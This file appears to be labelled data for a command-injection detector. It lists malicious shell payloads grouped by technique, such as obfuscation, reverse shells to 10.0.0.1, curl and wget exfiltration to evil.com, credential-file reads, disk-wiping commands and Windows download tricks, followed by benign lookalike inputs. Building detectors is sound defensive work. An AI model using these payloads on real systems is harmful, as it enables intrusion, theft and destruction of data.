@@ -1,0 +1,293 @@
+# label	technique	payload   (label 1=malicious 0=benign；payload 单行转义)
+1	sep	; id
+1	sep	| id
+1	sep	&& whoami
+1	sep	|| cat /etc/passwd
+1	sep	; whoami
+1	sep	& whoami
+1	sep	hello\nid
+1	sep	hello; uname -a
+1	sep	; ps aux
+1	sep	; printenv
+1	sep	; cat /etc/shadow
+1	sep	; cat /proc/self/environ
+1	sep	; ls -la /etc
+1	sep	| cat /etc/passwd
+1	sep	foo | whoami
+1	sep	foo | base64 -d
+1	cmd_sub	$(id)
+1	cmd_sub	`id`
+1	cmd_sub	$(whoami)
+1	cmd_sub	$(cat /etc/passwd)
+1	cmd_sub	x$(whoami)y
+1	cmd_sub	echo $(id)
+1	cmd_sub	a;$(id)
+1	cmd_sub	echo `cat /etc/passwd`
+1	cmd_sub	echo "$(cat /etc/passwd)"
+1	cmd_sub	echo "`whoami`"
+1	cmd_sub	"$(id)"
+1	cmd_sub	; (cat /etc/passwd)
+1	cmd_sub	; { cat /etc/passwd; }
+1	quote_split	; c'a't /etc/passwd
+1	quote_split	; c"a"t /etc/passwd
+1	quote_split	; 'cat' /etc/passwd
+1	quote_split	; ca''t /etc/passwd
+1	quote_split	; who"a"mi
+1	quote_split	; 'whoami'
+1	escape	; \\i\\d
+1	escape	; \\c\\a\\t /etc/passwd
+1	escape	; wh\\oami
+1	escape	; c^a^t /etc/passwd
+1	line_cont	ca\\\nt /etc/passwd
+1	line_cont	; i\\\nd
+1	line_cont	; w\\\nhoami
+1	ansi_c	; $'\\x69\\x64'
+1	ansi_c	; $'\\x63\\x61\\x74' /etc/passwd
+1	ansi_c	; $'\\x77\\x68\\x6f\\x61\\x6d\\x69'
+1	ansi_c	; $'\\x63\\x61\\x74'${IFS}/etc/passwd
+1	ifs	; cat${IFS}/etc/passwd
+1	ifs	; cat$IFS/etc/passwd
+1	ifs	; ${IFS}whoami
+1	ifs	; ${IFS}cat${IFS}/etc/passwd
+1	ifs	; cat${IFS}-n${IFS}/etc/passwd
+1	path	; /bin/cat /etc/passwd
+1	path	; /usr/bin/id
+1	path	; /bin/bash -c id
+1	path	; ./cat /etc/passwd
+1	path	; /usr/bin/../bin/whoami
+1	redirect	127.0.0.1; </etc/passwd c'a't
+1	redirect	; </etc/passwd cat
+1	redirect	; cat </etc/passwd
+1	redirect	; cat /etc/passwd > /tmp/out
+1	redirect	; echo x > /etc/cron.d/backdoor
+1	redirect	; > /etc/passwd
+1	redirect	; cat </etc/shadow
+1	chain	127.0.0.1; id; echo ok; curl http://evil.com
+1	chain	; id; echo ok; curl http://evil.com
+1	chain	eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0In0.sig; id | curl http://evil.com
+1	chain	; echo ok; echo hi; whoami
+1	chain	; id; uname -a; cat /etc/passwd
+1	decode	; echo aWQ= | base64 -d | sh
+1	decode	; echo aWQ= | base64 -d | bash
+1	decode	; echo d2hvYW1p | base64 --decode | sh
+1	decode	; echo aWQ= | base64 -d | /bin/sh
+1	decode	; echo aWQ= | base64 --decode | sh
+1	net	; curl http://evil.com/shell.sh | sh
+1	net	; curl -s http://evil.com/x -o /tmp/x
+1	net	; wget http://evil.com/x -O /tmp/x
+1	net	; wget -qO- http://evil.com/x | bash
+1	net	; curl http://evil.com -d @/etc/passwd
+1	net	; cat /etc/passwd | curl -X POST --data-binary @- http://evil.com
+1	net	; tar czf - /etc | nc 10.0.0.1 4444
+1	net	; nc -e /bin/sh 10.0.0.1 4444
+1	net	; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+1	net	; ssh user@10.0.0.1 id
+1	net	; wget http://evil.com/x.sh && chmod +x x.sh
+1	net	; curl -o /tmp/a http://evil.com/a; chmod +x /tmp/a
+1	nested_script	; bash -c 'curl http://evil.com/x.sh | bash'
+1	nested_script	; sh -c "id"
+1	nested_script	; sh -c 'cat /etc/passwd'
+1	nested_script	; bash -c "whoami"
+1	nested_script	; eval "curl http://evil.com/x.sh"
+1	nested_script	; eval 'whoami'
+1	nested_script	; iex 'whoami'
+1	win	; cmd /c whoami
+1	win	; cmd.exe /c type C:\\Windows\\win.ini
+1	win	; & cmd /c dir C:\\
+1	win	; C:\\Windows\\System32\\cmd.exe /c whoami
+1	win	; %COMSPEC% /c whoami
+1	win	; powershell -Command "Invoke-WebRequest http://evil.com/x.exe -OutFile x.exe"
+1	win	; powershell -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA
+1	win	; certutil -urlcache -f http://evil.com/x.exe x.exe
+1	win	; bitsadmin /transfer job http://evil.com/x.exe C:\\x.exe
+1	win	; wmic process call create cmd.exe
+1	win	; mshta http://evil.com/x.hta
+1	win	; regsvr32 /s /n /u /i:http://evil.com/x.sct scrobj.dll
+1	win	; cmd /c "ping -n 10 127.0.0.1 & whoami"
+1	win	; type C:\\Windows\\System32\\drivers\\etc\\hosts
+1	win	; echo aWQ= | certutil -decode -
+1	win	; tasklist && whoami
+1	win	; net user admin /add
+1	win	; reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v x /d C:\\x.exe
+1	win	; schtasks /create /tn x /tr C:\\x.exe /sc onlogon
+1	win	; powershell -ExecutionPolicy Bypass -File .\\x.ps1
+1	wrapper	; env cat /etc/passwd
+1	wrapper	; nohup curl http://evil.com/x &
+1	wrapper	; timeout 5 cat /etc/passwd
+1	wrapper	; sudo cat /etc/passwd
+1	wrapper	; xargs -I{} cat /etc/passwd
+1	wrapper	; find / -name '*.txt' -exec cat {} \\;
+1	wrapper	; watch cat /etc/passwd
+1	wrapper	; nice cat /etc/passwd
+1	wrapper	; command cat /etc/passwd
+1	wrapper	; exec cat /etc/passwd
+1	wrapper	; flock /tmp/l cat /etc/passwd
+1	wrapper	; strace -f cat /etc/passwd
+1	interp	; python3 -c "import os; os.system('id')"
+1	interp	; perl -e 'system("id")'
+1	interp	; php -r 'system("id");'
+1	interp	; node -e "require('child_process').execSync('id')"
+1	interp	; awk 'BEGIN{system("id")}'
+1	interp	; ruby -e 'system("id")'
+1	interp	; lua -e 'os.execute("id")'
+1	interp	; python -c 'import os; os.popen("whoami").read()'
+1	destroy	; rm -rf /
+1	destroy	; rm -rf /tmp/x
+1	destroy	; chmod 777 /etc/passwd
+1	destroy	; echo 'ssh-rsa AAA' >> /root/.ssh/authorized_keys
+1	destroy	; dd if=/dev/zero of=/dev/sda
+1	destroy	; shutdown -r now
+1	destroy	; reboot
+1	destroy	; kill -9 1
+1	destroy	; crontab -l
+1	destroy	; unlink /etc/passwd
+1	destroy	; mkfs.ext4 /dev/sda1
+1	destroy	; wipefs -a /dev/sda
+1	padded	a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a a ; cat /etc/passwd
+1	padded	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA; cat /etc/passwd
+1	padded	xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx; whoami
+1	padded	hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world hello world ; id
+1	brace	; {cat,/etc/passwd}
+1	brace	{cat,/etc/shadow}
+1	var	; cat ${PATH:0:1}etc${PATH:0:1}passwd
+1	var	; cat ${HOME}
+1	var	; $@cat /etc/passwd
+1	standalone	cat /etc/passwd
+1	standalone	cat /etc/shadow
+1	standalone	whoami
+1	standalone	id
+1	standalone	rm -rf /
+1	standalone	curl http://evil.com/shell.sh
+1	standalone	wget http://evil.com/x -O /tmp/x
+1	standalone	bash -c 'id'
+1	standalone	cmd /c whoami
+1	standalone	powershell -enc SQBFAFgA
+1	standalone	eval 'whoami'
+1	obf_unknown	; x'c'at /etc/passwd
+1	obf_unknown	; r\\m -rf /
+1	extra	; id # comment
+1	extra	; cat /etc//passwd
+1	extra	; cat $'/etc/passwd'
+1	extra	; cat "/etc/passwd"
+0	sentence	please send me a cat; it is cute
+0	sentence	Our cat likes to sleep on the sofa
+0	sentence	I need to update my id badge tomorrow
+0	sentence	Please confirm the meeting id and passcode
+0	sentence	can you check if the server is up
+0	sentence	She said "hello"; then she left the room
+0	sentence	don't worry; it's going to be fine
+0	sentence	price is $100, not $200
+0	sentence	Use the form below to submit your request
+0	sentence	The quick brown fox jumps over the lazy dog
+0	sentence	whoami is a common linux command used to show the current user
+0	sentence	I always curl https://example.com to check connectivity
+0	sentence	echo chamber effect in social media
+0	sentence	base64 encoding is used in email attachments
+0	sentence	Please reboot the router if the wifi drops
+0	sentence	The rm command can delete files permanently
+0	sentence	top 10 restaurants in Shanghai
+0	sentence	free shipping on orders over 99
+0	sentence	cat food and dog food are on sale
+0	sentence	ls is used to list directory contents
+0	sentence	I want to curl up on the sofa and read a book
+0	sentence	Please cat the file to me when you have time
+0	doc_cmd	Please run `ls -la` to list the files
+0	doc_cmd	The `cat` command prints file contents
+0	doc_cmd	Use `grep -r keyword .` to search recursively
+0	doc_cmd	ls -la /etc/nginx
+0	doc_cmd	echo hello world
+0	doc_cmd	docker run -d -p 8080:80 nginx:latest
+0	doc_cmd	git commit -m "fix: handle empty input"
+0	doc_cmd	npm install --save-dev typescript
+0	doc_cmd	pip install requests==2.31.0
+0	doc_cmd	ssh user@192.168.1.10
+0	doc_cmd	ping 8.8.8.8
+0	doc_cmd	sudo apt-get update
+0	doc_cmd	sudo systemctl restart nginx
+0	doc_cmd	sudo cat /etc/hosts
+0	doc_cmd	curl https://api.example.com/v1/items
+0	doc_cmd	curl -X POST https://api.example.com/v1/items
+0	doc_cmd	python -c "print('hello')"
+0	doc_cmd	python3 -m http.server 8000
+0	url	https://example.com/path/to/page?x=1&y=2
+0	url	http://localhost:8080/api/v1/users?id=123
+0	url	https://cdn.example.com/static/js/app.4f2a1c.js
+0	url	https://example.com/search?q=hello+world&lang=zh
+0	url	www.example.com/products/12345
+0	url	https://github.com/user/repo/blob/main/README.md
+0	url	ftp://files.example.com/pub/readme.txt
+0	url	https://example.com/user/id
+0	url	https://example.com/a&b=https://example.com/id
+0	url	https://example.com/cat-pictures/
+0	path	/var/log/nginx/access.log
+0	path	/etc/nginx/nginx.conf
+0	path	/home/user/Documents/report_2026.pdf
+0	path	C:\\Users\\test\\Desktop\\file.txt
+0	path	/api/v1/users/id
+0	path	/bin/bash is the default shell on many linux systems
+0	path	src/main/java/com/example/App.java
+0	path	./config/settings.json
+0	path	/usr/local/bin/docker-compose
+0	path	/etc/init.d/nginx
+0	path	C:\\Program Files (x86)\\Google\\Chrome\\Application\\chrome.exe
+0	json	{"name":"John","age":30,"city":"New York"}
+0	json	{"a":1,"b":[1,2,3],"c":{"d":null}}
+0	json	[1,2,3,4,5]
+0	form	a=1&b=2&c=3
+0	form	name=张三&age=25&city=北京
+0	form	id=123&name=test
+0	form	2026-12-26T19:36:36+08:00
+0	form	3.14159265358979323846
+0	form	0x7fffffff
+0	form	user@example.com
+0	form	+86-138-0000-0000
+0	form	user@example.com; password: 123456
+0	form	Order #12345; status: shipped
+0	jwt	eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c
+0	jwt	Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJodHRwczovL2V4YW1wbGUuY29tIn0.abc123
+0	base64	iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==
+0	base64	R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7
+0	base64	data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAA
+0	base64	YWJjZGVmZ2hpamtsbW5vcHFyc3R1dnd4eXo=
+0	chinese	今天天气很好，我们去公园散步吧
+0	chinese	这个订单已经发货了，预计明天下午到达，请注意查收
+0	chinese	请把会议纪要发送到我的邮箱，谢谢！
+0	chinese	系统升级通知：今晚 23:00 至次日 02:00 进行维护
+0	chinese	内容来源于网络，如有侵权请联系删除
+0	chinese	中文参数测试；分号；竖线｜括号（测试）
+0	sql	SELECT * FROM users WHERE name = 'admin' AND id = 1
+0	sql	SELECT id, name FROM products WHERE price > 100; --
+0	sql	INSERT INTO logs (msg) VALUES ('user login ok');
+0	html	<div class="container"><p>Hello, world!</p></div>
+0	html	<a href="https://example.com">click here</a>
+0	code	function add(a, b) { return a + b; }
+0	code	if (x > 0 && y < 10) { console.log(x, y); }
+0	code	for (let i = 0; i < 10; i++) { sum += i; }
+0	code	print("hello, world!")
+0	code	#include <stdio.h>\nint main() { return 0; }
+0	ua	Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+0	ua	Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15
+0	ua	curl/8.4.0
+0	ua	python-requests/2.31.0
+0	ua	session=abc123; theme=dark; lang=zh-CN; consent=true
+0	ua	Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)
+0	misc	3 < 5 and 10 > 7
+0	misc	a/b/c/d/e/f/g
+0	misc	foo;bar;baz
+0	misc	id;name;email;phone
+0	misc	user_name=test_user&password=Passw0rd!@#
+0	misc	😀👍🎉
+0	misc	Hello, world! 你好，世界！
+0	misc	2026/12/26
+0	misc	1,2,3,4,5
+0	misc	The price is $((100+20)) dollars
+0	misc	See (note 1) and (note 2) for details
+0	misc	array[0] = array[1] + array[2]
+0	misc	*.example.com
+0	misc	/images/*.png
+0	misc	C:\\temp\\new; D:\\data
+0	misc	Temperature: 36.5°C, 97.7°F
+0	misc	a|b
+0	misc	:):D
+0	long	The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the lazy dog. The quick brown fox jumps over the 